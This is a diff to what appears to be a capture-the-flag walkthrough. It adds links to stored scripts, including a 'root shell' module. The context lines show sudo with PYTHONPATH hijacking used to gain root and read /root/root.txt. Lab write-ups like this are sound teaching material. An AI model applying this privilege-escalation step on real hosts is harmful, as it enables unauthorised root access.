@@ -169,6 +169,8 @@ def main():
 if __name__ == "__main__":                                                                  
     main() 
 ```
+The recovered digest program is stored as [hasher.py](../../../scripts/string-hashing/hasher.py).
+
 ### We can escalate privileges using Python Library Hijacking via PYTHONPATH
 ```bash
 # Create the malicious module in /tmp
@@ -181,6 +183,8 @@ EOF
 cd /tmp
 sudo PYTHONPATH=. /usr/bin/python3 /home/hazel/hasher.py
 ```
+The recorded module is stored as [hashlib-shim-root-shell.py](../../../scripts/host-privilege/hashlib-shim-root-shell.py).
+
 ### Root Flag
 ```bash
 cat /root/root.txt
